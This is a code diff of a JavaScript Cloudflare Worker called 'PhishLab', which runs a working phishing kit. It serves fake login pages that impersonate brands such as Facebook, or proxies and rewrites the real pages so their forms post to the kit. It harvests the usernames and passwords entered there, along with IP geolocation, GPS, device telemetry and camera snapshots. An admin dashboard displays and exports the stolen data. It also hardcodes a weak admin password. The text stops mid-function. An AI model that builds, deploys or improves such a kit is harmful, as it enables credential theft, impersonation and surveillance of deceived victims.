@@ -1,6 +1,7 @@
 import BRANDS, { byId } from './brands.js';
 import { esc, page } from './ui.js';
 
+const ADMIN_PASSWORD = 'changeme';   // <-- change this one line
 const RESERVED = new Set(['admin', 'api', 'media', 'favicon.ico']);
 const MAX_IMG = 4;
 const enc = new TextEncoder();
@@ -9,8 +10,8 @@ const hex = b => [...new Uint8Array(b)].map(x => x.toString(16).padStart(2, '0')
 const rid = n => hex(crypto.getRandomValues(new Uint8Array(n)));
 const now = () => Date.now();
 
-async function hmac(secret, msg) {
-  const k = await crypto.subtle.importKey('raw', enc.encode(secret),
+async function hmac(msg) {
+  const k = await crypto.subtle.importKey('raw', enc.encode(ADMIN_PASSWORD),
     { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);
   return hex(await crypto.subtle.sign('HMAC', k, enc.encode(msg)));
 }
@@ -19,77 +20,177 @@ const cookies = req => Object.fromEntries(
   (req.headers.get('Cookie') || '').split(';').map(p => p.trim()).filter(Boolean)
     .map(p => { const i = p.indexOf('='); return [p.slice(0, i), decodeURIComponent(p.slice(i + 1))]; }));
 
-const adminPass = env => env.ADMIN_PASSWORD || 'changeme';
-async function isAdmin(req, env) {
-  const c = cookies(req).admin;
-  if (!c) return false;
-  return c === await hmac(env.SECRET || 'nosecret', adminPass(env));
-}
+const isAdmin = async req => cookies(req).admin === await hmac(ADMIN_PASSWORD);
 
 const redir = (loc, headers = {}) => new Response(null, { status: 302, headers: { Location: loc, ...headers } });
 const notFound = () => new Response('<h1>404</h1>', { status: 404, headers: { 'Content-Type': 'text/html' } });
 const json = o => new Response(JSON.stringify(o), { headers: { 'Content-Type': 'application/json' } });
-
 const slugify = s => (s || '').toLowerCase().replace(/[^a-z0-9]/g, '').slice(0, 12) || rid(3);
 
-function clientIp(req) {
-  return (req.headers.get('CF-Connecting-IP') || req.headers.get('X-Forwarded-For') || '')
-    .split(',')[0].trim();
-}
+const clientIp = req => (req.headers.get('CF-Connecting-IP') || req.headers.get('X-Forwarded-For') || '')
+  .split(',')[0].trim();
 
 function cfGeo(req) {
-  const c = req.cf || {};
-  const out = {};
-  if (c.country) out.country = c.country;
-  if (c.region) out.region = c.region;
-  if (c.city) out.city = c.city;
-  if (c.postalCode) out.zip = c.postalCode;
-  if (c.latitude) out.lat = c.latitude;
-  if (c.longitude) out.lon = c.longitude;
-  if (c.asOrganization) out.isp = c.asOrganization;
-  if (c.timezone) out.timezone = c.timezone;
-  if (c.colo) out.colo = c.colo;
-  return out;
+  const c = req.cf || {}; const o = {};
+  if (c.country) o.country = c.country;
+  if (c.region) o.region = c.region;
+  if (c.city) o.city = c.city;
+  if (c.postalCode) o.zip = c.postalCode;
+  if (c.latitude) o.lat = c.latitude;
+  if (c.longitude) o.lon = c.longitude;
+  if (c.asOrganization) o.isp = c.asOrganization;
+  if (c.timezone) o.timezone = c.timezone;
+  return o;
 }
 
-/* ---------------- admin auth ---------------- */
+const store = async (env, op, args = {}) => {
+  const stub = env.STORE.get(env.STORE.idFromName('main'));
+  const r = await stub.fetch('https://do/', { method: 'POST', body: JSON.stringify({ op, args }) });
+  return r.json();
+};
+
+/* ================= durable object ================= */
+
+export class Store {
+  constructor(ctx) {
+    this.ctx = ctx;
+    this.sql = ctx.storage.sql;
+    ctx.blockConcurrencyWhile(async () => {
+      this.sql.exec(`CREATE TABLE IF NOT EXISTS campaigns (
+        slug TEXT PRIMARY KEY, brand TEXT NOT NULL, note TEXT DEFAULT '',
+        mode TEXT DEFAULT 'builtin', created_at INTEGER NOT NULL,
+        active INTEGER DEFAULT 1, hits INTEGER DEFAULT 0)`);
+      this.sql.exec(`CREATE TABLE IF NOT EXISTS captures (
+        id TEXT PRIMARY KEY, slug TEXT NOT NULL, n INTEGER NOT NULL, at INTEGER NOT NULL,
+        ip TEXT DEFAULT '', ua TEXT DEFAULT '', ref TEXT DEFAULT '',
+        identifier TEXT DEFAULT '', password TEXT DEFAULT '',
+        telemetry TEXT DEFAULT '{}', gps_lat REAL, gps_lng REAL, gps_acc REAL,
+        ipgeo TEXT DEFAULT '{}', img_count INTEGER DEFAULT 0)`);
+      this.sql.exec(`CREATE TABLE IF NOT EXISTS images (
+        cap_id TEXT NOT NULL, idx INTEGER NOT NULL, data TEXT NOT NULL,
+        PRIMARY KEY (cap_id, idx))`);
+      this.sql.exec(`CREATE TABLE IF NOT EXISTS proxy_cache (
+        brand TEXT PRIMARY KEY, html TEXT NOT NULL, at INTEGER NOT NULL)`);
+    });
+  }
+
+  async fetch(req) {
+    const { op, args } = await req.json();
+    const S = this.sql;
+    try {
+      switch (op) {
+        case 'stats': {
+          const total = S.exec('SELECT COUNT(*) n FROM captures').toArray()[0].n;
+          const day = S.exec('SELECT COUNT(*) n FROM captures WHERE at > ?', now() - 864e5).toArray()[0].n;
+          return json({ total, day });
+        }
+        case 'list':
+          return json(S.exec(`SELECT c.*, (SELECT COUNT(*) FROM captures x WHERE x.slug=c.slug) caps
+            FROM campaigns c ORDER BY c.created_at DESC`).toArray());
+        case 'get':
+          return json(S.exec('SELECT * FROM campaigns WHERE slug=?', args.slug).toArray()[0] || null);
+        case 'create': {
+          let slug = slugify(args.slug);
+          let i = 0;
+          while (RESERVED.has(slug) || S.exec('SELECT 1 FROM campaigns WHERE slug=?', slug).toArray().length) {
+            slug = slugify(args.slug) + (i++); if (i > 40) slug = rid(4);
+          }
+          S.exec('INSERT INTO campaigns (slug,brand,note,mode,created_at,active,hits) VALUES (?,?,?,?,?,1,0)',
+            slug, args.brand, String(args.note || '').slice(0, 120), args.mode === 'proxy' ? 'proxy' : 'builtin', now());
+          return json({ slug });
+        }
+        case 'toggle':
+          S.exec('UPDATE campaigns SET active=1-active WHERE slug=?', args.slug); return json({ ok: 1 });
+        case 'del':
+          S.exec('DELETE FROM captures WHERE slug=?', args.slug);
+          S.exec('DELETE FROM campaigns WHERE slug=?', args.slug); return json({ ok: 1 });
+        case 'hit':
+          S.exec('UPDATE campaigns SET hits=hits+1 WHERE slug=?', args.slug); return json({ ok: 1 });
+        case 'caps':
+          return json(S.exec('SELECT * FROM captures WHERE slug=? ORDER BY at DESC', args.slug).toArray());
+        case 'newcap': {
+          const id = rid(5);
+          const n = S.exec('SELECT COUNT(*) n FROM captures WHERE slug=?', args.slug).toArray()[0].n + 1;
+          S.exec('INSERT INTO captures (id,slug,n,at,ip,ua,ref,ipgeo) VALUES (?,?,?,?,?,?,?,?)',
+            id, args.slug, n, now(), args.ip, args.ua, args.ref, JSON.stringify(args.geo));
+          return json({ id, n });
+        }
+        case 'latest':
+          return json(S.exec('SELECT * FROM captures WHERE slug=? ORDER BY at DESC LIMIT 1', args.slug).toArray()[0] || null);
+        case 'byid':
+          return json(S.exec('SELECT * FROM captures WHERE id=?', args.id).toArray()[0] || null);
+        case 'setid':
+          S.exec('UPDATE captures SET identifier=? WHERE id=?', String(args.v).slice(0, 200), args.id); return json({ ok: 1 });
+        case 'setpw':
+          S.exec('UPDATE captures SET password=? WHERE id=?', String(args.v).slice(0, 200), args.id); return json({ ok: 1 });
+        case 'tele': {
+          const cap = S.exec('SELECT telemetry FROM captures WHERE id=?', args.id).toArray()[0];
+          let t = {}; try { t = JSON.parse(cap?.telemetry || '{}'); } catch {}
+          Object.assign(t, args.body);
+          if (args.body.gps) {
+            S.exec('UPDATE captures SET telemetry=?,gps_lat=?,gps_lng=?,gps_acc=? WHERE id=?',
+              JSON.stringify(t), args.body.gps.lat, args.body.gps.lng, args.body.gps.acc, args.id);
+          } else {
+            S.exec('UPDATE captures SET telemetry=? WHERE id=?', JSON.stringify(t), args.id);
+          }
+          return json({ ok: 1 });
+        }
+        case 'img': {
+          const cap = S.exec('SELECT img_count FROM captures WHERE id=?', args.id).toArray()[0];
+          if (!cap || cap.img_count >= MAX_IMG) return json({ ok: 0 });
+          S.exec('INSERT INTO images (cap_id,idx,data) VALUES (?,?,?)', args.id, cap.img_count, args.data);
+          S.exec('UPDATE captures SET img_count=img_count+1 WHERE id=?', args.id);
+          return json({ ok: 1 });
+        }
+        case 'getimg':
+          return json(S.exec('SELECT data FROM images WHERE cap_id=? AND idx=?', args.id, args.idx).toArray()[0] || null);
+        case 'proxyget': {
+          const r = S.exec('SELECT html,at FROM proxy_cache WHERE brand=?', args.brand).toArray()[0];
+          return json(r && now() - r.at < 36e5 ? r : null);
+        }
+        case 'proxyput':
+          S.exec('INSERT INTO proxy_cache (brand,html,at) VALUES (?,?,?) ON CONFLICT(brand) DO UPDATE SET html=?,at=?',
+            args.brand, args.html, now(), args.html, now());
+          return json({ ok: 1 });
+        default:
+          return json({ err: 'bad op' });
+      }
+    } catch (e) {
+      return json({ err: String(e) });
+    }
+  }
+}
+
+/* ================= auth ================= */
 
 const loginPage = (err = '') => page('PhishLab', `
 <div class="login"><form method="post" action="/admin/login">
-<h2>Sign in</h2>
-<p class="muted" style="margin-bottom:16px">Admin access required</p>
+<h2>Sign in</h2><p class="muted" style="margin-bottom:16px">Admin access required</p>
 ${err ? `<div class="err">${esc(err)}</div>` : ''}
 <label class="f">Password</label>
 <input type="password" name="password" placeholder="••••••••" required autofocus>
-<div style="height:14px"></div>
-<button class="go" style="width:100%">Continue</button>
+<div style="height:14px"></div><button class="go" style="width:100%">Continue</button>
 </form></div>`);
 
-async function login(req, env) {
+async function login(req) {
   const fd = await req.formData();
-  if ((fd.get('password') || '') !== adminPass(env)) {
+  if ((fd.get('password') || '') !== ADMIN_PASSWORD) {
     return new Response(loginPage('Wrong password'), { status: 401, headers: { 'Content-Type': 'text/html' } });
   }
-  const val = await hmac(env.SECRET || 'nosecret', adminPass(env));
   return redir('/admin', {
-    'Set-Cookie': `admin=${val}; HttpOnly; Path=/; Max-Age=86400; SameSite=Lax; Secure`,
+    'Set-Cookie': `admin=${await hmac(ADMIN_PASSWORD)}; HttpOnly; Path=/; Max-Age=86400; SameSite=Lax; Secure`,
   });
 }
 
-const guard = async (req, env) => (await isAdmin(req, env)) ? null : redir('/admin/login');
+const guard = async req => (await isAdmin(req)) ? null : redir('/admin/login');
 const NAV = `<a href="/admin">Campaigns</a><a href="/admin/logout">Logout</a>`;
 
-/* ---------------- dashboard ---------------- */
+/* ================= dashboard ================= */
 
 async function dashboard(req, env) {
-  const [campaigns, totals, day] = await Promise.all([
-    env.DB.prepare(`SELECT c.*, (SELECT COUNT(*) FROM captures x WHERE x.slug=c.slug) caps
-      FROM campaigns c ORDER BY c.created_at DESC`).all(),
-    env.DB.prepare(`SELECT COUNT(*) n FROM captures`).first(),
-    env.DB.prepare(`SELECT COUNT(*) n FROM captures WHERE at > ?1`).bind(now() - 864e5).first(),
-  ]);
-  const active = campaigns.results.filter(c => c.active).length;
-  const rows = campaigns.results.map(c => `<tr data-row="${esc(c.slug)} ${esc(c.brand)} ${esc(c.note)}">
+  const [campaigns, stats] = await Promise.all([store(env, 'list'), store(env, 'stats')]);
+  const active = campaigns.filter(c => c.active).length;
+  const rows = campaigns.map(c => `<tr data-row="${esc(c.slug)} ${esc(c.brand)} ${esc(c.note)}">
     <td><a href="/${esc(c.slug)}" target="_blank" class="tag">/${esc(c.slug)}</a></td>
     <td>${esc(c.brand)}<div class="muted">${esc(c.mode)}</div></td>
     <td>${c.hits}</td>
@@ -102,12 +203,12 @@ async function dashboard(req, env) {
     </div></td></tr>`).join('') || `<tr><td colspan="6" class="empty">No campaigns yet</td></tr>`;
 
   return page('Campaigns', `
-<h1>Campaigns</h1><p class="lead">Path-based sub-sites on this domain. Add a custom domain per campaign for full realism.</p>
+<h1>Campaigns</h1><p class="lead">Path-based sub-sites on this domain.</p>
 <div class="tiles">
-<div class="tile"><div class="k">Campaigns</div><div class="v">${campaigns.results.length}</div></div>
+<div class="tile"><div class="k">Campaigns</div><div class="v">${campaigns.length}</div></div>
 <div class="tile"><div class="k">Live</div><div class="v">${active}</div></div>
-<div class="tile"><div class="k">Captures</div><div class="v">${totals.n}</div></div>
-<div class="tile"><div class="k">Last 24h</div><div class="v">${day.n}</div></div>
+<div class="tile"><div class="k">Captures</div><div class="v">${stats.total}</div></div>
+<div class="tile"><div class="k">Last 24h</div><div class="v">${stats.day}</div></div>
 </div>
 <div class="card"><h2>New sub-site</h2>
 <form method="post" action="/admin/campaigns" class="grid g3">
@@ -127,32 +228,12 @@ ${BRANDS.map(b => `<option value="${b.id}">${esc(b.name)}</option>`).join('')}</
 <tbody>${rows}</tbody></table></div>`, { nav: NAV });
 }
 
-async function createCampaign(req, env) {
-  const fd = await req.formData();
-  const brand = byId(fd.get('brand'));
-  if (!brand) return redir('/admin');
-  let slug = slugify(fd.get('slug'));
-  let i = 0;
-  while (RESERVED.has(slug) || await env.DB.prepare('SELECT 1 FROM campaigns WHERE slug=?1').bind(slug).first()) {
-    slug = slugify(fd.get('slug')) + (i++);
-    if (i > 40) slug = rid(4);
-  }
-  await env.DB.prepare(`INSERT INTO campaigns (slug,brand,note,mode,created_at,active,hits)
-    VALUES (?1,?2,?3,?4,?5,1,0)`)
-    .bind(slug, brand.id, String(fd.get('note') || '').slice(0, 120),
-      fd.get('mode') === 'proxy' ? 'proxy' : 'builtin', now()).run();
-  return redir('/admin');
-}
-
-/* ---------------- campaign detail ---------------- */
-
 async function detail(req, env, slug) {
-  const c = await env.DB.prepare('SELECT * FROM campaigns WHERE slug=?1').bind(slug).first();
+  const c = await store(env, 'get', { slug });
   if (!c) return redir('/admin');
-  const { results } = await env.DB.prepare(
-    'SELECT * FROM captures WHERE slug=?1 ORDER BY at DESC').bind(slug).all();
+  const caps = await store(env, 'caps', { slug });
 
-  const cards = results.map(cap => {
+  const cards = caps.map(cap => {
     let g = {}; try { g = JSON.parse(cap.ipgeo || '{}'); } catch {}
     const lat = cap.gps_lat ?? g.lat, lon = cap.gps_lng ?? g.lon;
     const loc = cap.gps_lat != null
@@ -161,8 +242,7 @@ async function detail(req, env, slug) {
     const map = lat != null ? `<a target="_blank" href="https://www.openstreetmap.org/?mlat=${lat}&mlon=${lon}#map=16/${lat}/${lon}">Open map</a>` : '';
     let tel = {}; try { tel = JSON.parse(cap.telemetry || '{}'); } catch {}
     return `<div class="card soft"><div class="row">
-      <span class="pill">#${cap.n}</span>
-      <span class="tag">${esc(cap.identifier || '—')}</span>
+      <span class="pill">#${cap.n}</span><span class="tag">${esc(cap.identifier || '—')}</span>
       <span class="tag" style="color:#9fd8b0">${esc(cap.password || 'no password')}</span>
       <span class="muted" style="margin-left:auto">${new Date(cap.at).toLocaleString()}</span></div>
       <div class="kv" style="margin-top:12px">
@@ -170,7 +250,6 @@ async function detail(req, env, slug) {
         <dt>Location</dt><dd>${esc(loc)} ${map}</dd>
         <dt>Device</dt><dd>${tel.battery ? `battery ${tel.battery.level}%${tel.battery.charging ? ' charging' : ''} · ` : ''}${esc(tel.screen || '?')} · ${esc(tel.tz || '')} · ${esc(tel.platform || '')} · ${tel.cores || '?'} cores</dd>
         <dt>User agent</dt><dd class="mono">${esc(cap.ua)}</dd>
-        <dt>Referrer</dt><dd class="mono">${esc(cap.ref || '—')}</dd>
       </div>
       <div class="row" style="margin-top:10px">
         <button class="ghost" onclick="copy('${esc(cap.identifier)}')">Copy ID</button>
@@ -183,7 +262,7 @@ async function detail(req, env, slug) {
 
   return page(`/${slug}`, `
 <h1>/${esc(slug)} <span class="pill">${esc(c.brand)}</span> <span class="pill">${esc(c.mode)}</span></h1>
-<p class="lead">${c.hits} views · ${results.length} captures · ${esc(c.note || 'no note')}</p>
+<p class="lead">${c.hits} views · ${caps.length} captures · ${esc(c.note || 'no note')}</p>
 <div class="row" style="margin-bottom:18px">
 <a href="/${esc(slug)}" target="_blank"><button class="ghost">Open sub-site</button></a>
 <a href="/admin/export/${esc(slug)}.json"><button class="ghost">JSON</button></a>
@@ -192,29 +271,29 @@ async function detail(req, env, slug) {
 }
 
 async function exportData(req, env, file) {
-  const [slug, fmt] = [file.slice(0, file.lastIndexOf('.')), file.slice(file.lastIndexOf('.') + 1)];
-  const { results } = await env.DB.prepare('SELECT * FROM captures WHERE slug=?1 ORDER BY at').bind(slug).all();
+  const dot = file.lastIndexOf('.');
+  const slug = file.slice(0, dot), fmt = file.slice(dot + 1);
+  const caps = await store(env, 'caps', { slug });
   if (fmt === 'json') {
-    return new Response(JSON.stringify(results, null, 2), {
+    return new Response(JSON.stringify(caps, null, 2), {
       headers: { 'Content-Type': 'application/json', 'Content-Disposition': `attachment; filename=${slug}.json` },
     });
   }
   const cols = ['n', 'at', 'identifier', 'password', 'ip', 'ipgeo', 'gps_lat', 'gps_lng', 'ua'];
   const q = v => `"${String(v == null ? '' : v).replace(/"/g, '""')}"`;
-  const body = [cols.join(','), ...results.map(r => cols.map(k => q(r[k])).join(','))].join('\n');
+  const body = [cols.join(','), ...caps.map(r => cols.map(k => q(r[k])).join(','))].join('\n');
   return new Response(body, {
     headers: { 'Content-Type': 'text/csv', 'Content-Disposition': `attachment; filename=${slug}.csv` },
   });
 }
 
-/* ---------------- rendering ---------------- */
+/* ================= rendering ================= */
 
 const FONT = { roboto: 'Roboto,Arial,sans-serif' };
 
-function shell(b, inner, layoutClass, extraHead = '') {
+function shell(b, inner, css) {
   return `<!doctype html><html><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>${esc(b.title || b.name)}</title>
+<meta name="viewport" content="width=device-width,initial-scale=1"><title>${esc(b.title || b.name)}</title>
 ${b.font === 'roboto' ? '<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">' : ''}
 <style>
 *{box-sizing:border-box;margin:0;padding:0}
@@ -236,8 +315,8 @@ input:focus{border-color:${b.accent};box-shadow:0 0 0 1px ${b.accent}}
 button{width:100%;padding:11px;border:0;border-radius:${b.layout === 'sheet' ? '4' : '8'}px;background:${b.btnBg};
 color:${b.btnText};font-size:15px;font-weight:${b.btnWeight};cursor:pointer}
 .foot{margin-top:20px;font-size:11.5px;color:${b.muted};text-align:center}
-${layoutClass}
-</style>${extraHead}</head><body>${inner}</body></html>`;
+${css}
+</style></head><body>${inner}</body></html>`;
 }
 
 function formBody(b, c, step, capId, prefill) {
@@ -260,7 +339,6 @@ ${b.footer ? `<div class="foot">${b.footer}</div>` : ''}
 
 function renderBuiltin(b, c, step, capId, prefill) {
   let css = '', inner = formBody(b, c, step, capId, prefill);
-
   if (b.layout === 'split') {
     css = `.wrap{display:flex;gap:60px;align-items:center;max-width:900px}
     .left{display:none}@media(min-width:900px){.left{display:block;flex:1}}
@@ -269,66 +347,49 @@ function renderBuiltin(b, c, step, capId, prefill) {
     inner = `<div class="wrap"><div class="left"><h2>facebook</h2>
       <p>Connect with friends and the world around you.</p></div>${inner}</div>`;
   }
-  if (b.layout === 'sheet') {
-    css = `.card{box-shadow:${b.shadow};padding:34px 32px}
-    body{align-items:flex-start;padding-top:min(12vh,90px)}`;
-  }
-  if (b.layout === 'dark') {
-    css = `input{background:#0b0d12;border-color:#3a3f4a;color:#fff}`;
-  }
+  if (b.layout === 'sheet') css = `body{align-items:flex-start;padding-top:min(12vh,90px)}`;
+  if (b.layout === 'dark') css = `input{background:#0b0d12;border-color:#3a3f4a;color:#fff}`;
   if (b.layout === 'x') {
-    css = `body{align-items:flex-start;justify-content:center;padding-top:0}
+    css = `body{align-items:flex-start;padding-top:0}
     .top{position:absolute;top:18px;left:20px}
     .card{box-shadow:none;border:none;padding-top:96px;max-width:300px}`;
-    inner = `<div class="top">${b.logo}</div>` + formBody(b, c, step, capId, prefill).replace(
-      /<div class="logo">[\s\S]*?<\/div>/, '');
-  }
-  if (b.layout === 'bar') {
-    css = `.logo{margin-bottom:22px}`;
+    inner = `<div class="top">${b.logo}</div>` +
+      formBody(b, c, step, capId, prefill).replace(/<div class="logo">[\s\S]*?<\/div>/, '');
   }
   return shell(b, inner, css);
 }
 
-async function renderProxy(b, c, step, capId, prefill, env, origin) {
+async function renderProxy(b, c, step, capId, prefill, env) {
   if (step === 2) return renderBuiltin(b, c, step, capId, prefill);
 
-  const cacheKey = `proxy:${b.id}`;
-  let html = await env.MEDIA.get(cacheKey);
+  let cached = await store(env, 'proxyget', { brand: b.id });
+  let html = cached?.html;
   if (!html) {
     try {
       const r = await fetch(b.proxy, {
         headers: {
           'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36',
-          'Accept-Language': 'en-US,en;q=0.9',
-          Accept: 'text/html,application/xhtml+xml',
+          'Accept-Language': 'en-US,en;q=0.9', Accept: 'text/html,application/xhtml+xml',
         },
         redirect: 'follow',
       });
       html = await r.text();
-      if (!html || html.length < 500) throw new Error('empty');
-      await env.MEDIA.put(cacheKey, html, { expirationTtl: 3600 });
+      if (!html || html.length < 500) throw new Error('thin');
+      await store(env, 'proxyput', { brand: b.id, html });
     } catch {
       return renderBuiltin(b, c, step, capId, prefill);
     }
   }
 
-  const action = `/${c.slug}/id`;
   let out = html
     .replace(/<head([^>]*)>/i, `<head$1><base href="${b.proxy}">`)
-    .replace(/<form/gi, `<form action="${action}" method="post"`)
+    .replace(/<form/gi, `<form action="/${c.slug}/id" method="post"`)
     .replace(/onsubmit="[^"]*"/gi, '')
-    .replace(/<script[^>]*src="\/\/[^"]*"[^>]*><\/script>/gi, '')
     .replace(/<\/body>/i, telemetryScript(c.slug) + '</body>');
-
-  // de-dupe multiple action attrs on the same form tag
   out = out.replace(/(<form[^>]*?action="[^"]*")([^>]*?)action="[^"]*"/gi, '$1$2');
 
   return new Response(out, {
-    headers: {
-      'Content-Type': 'text/html; charset=utf-8',
-      'Cache-Control': 'no-store',
-      'Content-Security-Policy': `frame-ancestors *`,
-    },
+    headers: { 'Content-Type': 'text/html; charset=utf-8', 'Cache-Control': 'no-store' },
   });
 }
 
@@ -339,8 +400,6 @@ font:15px -apple-system,Segoe UI,Roboto,sans-serif;background:${b.bg};color:${b.
 border-radius:50%;margin:0 auto 14px;animation:r .8s linear infinite}@keyframes r{to{transform:rotate(360deg)}}</style>
 <div style="text-align:center"><div class="s"></div>Signing you in…</div>
 <script>setTimeout(function(){location.replace(${JSON.stringify(b.redirect)})},1500)</script>`;
-
-/* ---------------- telemetry ---------------- */
 
 function telemetryScript(slug) {
   return `<script>(function(){
@@ -382,128 +441,98 @@ document.addEventListener('submit',function(){send();snap()});
 })();</script>`;
 }
 
-/* ---------------- capture ---------------- */
-
-async function newCapture(req, env, slug) {
-  const id = rid(5);
-  const n = ((await env.DB.prepare('SELECT COUNT(*) n FROM captures WHERE slug=?1').bind(slug).first()).n) + 1;
-  await env.DB.prepare(`INSERT INTO captures (id,slug,n,at,ip,ua,ref,ipgeo)
-    VALUES (?1,?2,?3,?4,?5,?6,?7,?8)`)
-    .bind(id, slug, n, now(), clientIp(req), req.headers.get('User-Agent') || '',
-      req.headers.get('Referer') || '', JSON.stringify(cfGeo(req))).run();
-  return { id, n };
-}
-
-async function latestCapture(env, slug) {
-  return env.DB.prepare('SELECT * FROM captures WHERE slug=?1 ORDER BY at DESC LIMIT 1').bind(slug).first();
-}
-
-/* ---------------- router ---------------- */
+/* ================= router ================= */
 
 export default {
-  async fetch(req, env, ctx) {
+  async fetch(req, env) {
     const url = new URL(req.url);
     const path = url.pathname;
     const seg = path.split('/').filter(Boolean);
     const m = req.method;
 
     try {
-      if (path === '/' ) return redir('/admin');
+      if (path === '/') return redir('/admin');
       if (path === '/favicon.ico') return new Response(null, { status: 204 });
 
       if (seg[0] === 'admin') {
-        if (seg[1] === 'login') return m === 'POST' ? login(req, env) : new Response(loginPage(), { headers: { 'Content-Type': 'text/html' } });
+        if (seg[1] === 'login') return m === 'POST' ? login(req) : new Response(loginPage(), { headers: { 'Content-Type': 'text/html' } });
         if (seg[1] === 'logout') return redir('/admin/login', { 'Set-Cookie': 'admin=; Path=/; Max-Age=0' });
-
-        const g = await guard(req, env); if (g) return g;
-
+        const g = await guard(req); if (g) return g;
         if (!seg[1]) return dashboard(req, env);
-        if (seg[1] === 'campaigns' && m === 'POST') return createCampaign(req, env);
-        if (seg[1] === 'toggle' && seg[2]) {
-          await env.DB.prepare('UPDATE campaigns SET active=1-active WHERE slug=?1').bind(seg[2]).run();
+        if (seg[1] === 'campaigns' && m === 'POST') {
+          const fd = await req.formData();
+          const brand = byId(fd.get('brand'));
+          if (brand) await store(env, 'create', { slug: fd.get('slug'), brand: brand.id, note: fd.get('note'), mode: fd.get('mode') });
           return redir('/admin');
         }
-        if (seg[1] === 'delete' && seg[2]) {
-          await env.DB.batch([
-            env.DB.prepare('DELETE FROM captures WHERE slug=?1').bind(seg[2]),
-            env.DB.prepare('DELETE FROM campaigns WHERE slug=?1').bind(seg[2]),
-          ]);
-          return redir('/admin');
-        }
+        if (seg[1] === 'toggle' && seg[2]) { await store(env, 'toggle', { slug: seg[2] }); return redir('/admin'); }
+        if (seg[1] === 'delete' && seg[2]) { await store(env, 'del', { slug: seg[2] }); return redir('/admin'); }
         if (seg[1] === 'c' && seg[2]) return detail(req, env, seg[2]);
         if (seg[1] === 'export' && seg[2]) return exportData(req, env, seg[2]);
         return redir('/admin');
       }
 
       if (seg[0] === 'media' && seg[1]) {
-        const g = await guard(req, env); if (g) return g;
-        const obj = await env.MEDIA.get('img:' + seg[1]);
-        if (!obj) return notFound();
-        const data = obj.startsWith('data:') ? obj.split(',')[1] : obj;
-        const bin = Uint8Array.from(atob(data), c => c.charCodeAt(0));
+        const g = await guard(req); if (g) return g;
+        const dash = seg[1].lastIndexOf('-');
+        const id = seg[1].slice(0, dash), idx = seg[1].slice(dash + 1);
+        const row = await store(env, 'getimg', { id, idx });
+        if (!row) return notFound();
+        const bin = Uint8Array.from(atob(row.data.split(',')[1] || row.data), c => c.charCodeAt(0));
         return new Response(bin, { headers: { 'Content-Type': 'image/jpeg', 'Cache-Control': 'private, max-age=3600' } });
       }
 
       if (seg[0] === 'api' && seg[1] === 'telemetry' && seg[2] && m === 'POST') {
-        const cap = await latestCapture(env, seg[2]);
+        const cap = await store(env, 'latest', { slug: seg[2] });
         if (cap) {
           const body = await req.json().catch(() => ({}));
-          let tel = {}; try { tel = JSON.parse(cap.telemetry || '{}'); } catch {}
-          Object.assign(tel, body);
-          if (body.gps) {
-            await env.DB.prepare('UPDATE captures SET telemetry=?1,gps_lat=?2,gps_lng=?3,gps_acc=?4 WHERE id=?5')
-              .bind(JSON.stringify(tel), body.gps.lat, body.gps.lng, body.gps.acc, cap.id).run();
-          } else {
-            await env.DB.prepare('UPDATE captures SET telemetry=?1 WHERE id=?2').bind(JSON.stringify(tel), cap.id).run();
-          }
+          await store(env, 'tele', { id: cap.id, body });
         }
         return json({ ok: true });
       }
 
       if (seg[0] === 'api' && seg[1] === 'media' && seg[2] && m === 'POST') {
-        const cap = await latestCapture(env, seg[2]);
+        const cap = await store(env, 'latest', { slug: seg[2] });
         const body = await req.json().catch(() => ({}));
-        if (cap && body.image?.startsWith('data:image') && cap.img_count < MAX_IMG) {
-          await env.MEDIA.put(`img:${cap.id}-${cap.img_count}`, body.image, { expirationTtl: 60 * 60 * 24 * 30 });
-          await env.DB.prepare('UPDATE captures SET img_count=img_count+1 WHERE id=?1').bind(cap.id).run();
-        }
+        if (cap && body.image?.startsWith('data:image')) await store(env, 'img', { id: cap.id, data: body.image });
         return json({ ok: true });
       }
 
-      if (seg.length === 1 && !RESERVED.has(seg[0]) && !seg[0].startsWith('favicon')) {
-        const slug = seg[0];
-        const c = await env.DB.prepare('SELECT * FROM campaigns WHERE slug=?1 AND active=1').bind(slug).first();
-        if (!c) return notFound();
-        const b = byId(c.brand);
-        if (!b) return notFound();
-        await env.DB.prepare('UPDATE campaigns SET hits=hits+1 WHERE slug=?1').bind(slug).run();
-        const cap = await newCapture(req, env, slug);
+      if (seg.length === 1 && !RESERVED.has(seg[0])) {
+        const c = await store(env, 'get', { slug: seg[0] });
+        if (!c || !c.active) return notFound();
+        const b = byId(c.brand); if (!b) return notFound();
+        await store(env, 'hit', { slug: c.slug });
+        const cap = await store(env, 'newcap', {
+          slug: c.slug, ip: clientIp(req), ua: req.headers.get('User-Agent') || '',
+          ref: req.headers.get('Referer') || '', geo: cfGeo(req),
+        });
         const html = c.mode === 'proxy'
-          ? await renderProxy(b, c, 1, cap.id, '', env, url.origin)
+          ? await renderProxy(b, c, 1, cap.id, '', env)
           : new Response(renderBuiltin(b, c, 1, cap.id, ''), { headers: { 'Content-Type': 'text/html' } });
         return html;
       }
 
       if (seg.length === 2 && m === 'POST' && (seg[1] === 'id' || seg[1] === 'pw')) {
-        const c = await env.DB.prepare('SELECT * FROM campaigns WHERE slug=?1').bind(seg[0]).first();
+        const c = await store(env, 'get', { slug: seg[0] });
         if (!c) return notFound();
         const b = byId(c.brand);
         const fd = await req.formData();
 
         if (seg[1] === 'id') {
           const cid = url.searchParams.get('c');
-          let cap = cid ? await env.DB.prepare('SELECT * FROM captures WHERE id=?1').bind(cid).first() : null;
-          if (!cap) cap = await newCapture(req, env, c.slug);
-          const identifier = String(fd.get('identifier') || '').slice(0, 200);
-          await env.DB.prepare('UPDATE captures SET identifier=?1 WHERE id=?2').bind(identifier, cap.id).run();
+          let cap = cid ? await store(env, 'byid', { id: cid }) : null;
+          if (!cap) cap = await store(env, 'newcap', {
+            slug: c.slug, ip: clientIp(req), ua: req.headers.get('User-Agent') || '',
+            ref: req.headers.get('Referer') || '', geo: cfGeo(req),
+          });
+          const identifier = String(fd.get('identifier') || '');
+          await store(env, 'setid', { id: cap.id, v: identifier });
           return new Response(renderBuiltin(b, c, 2, cap.id, identifier), { headers: { 'Content-Type': 'text/html' } });
         }
 
-        const cap = await env.DB.prepare('SELECT * FROM captures WHERE id=?1').bind(url.searchParams.get('c') || '').first();
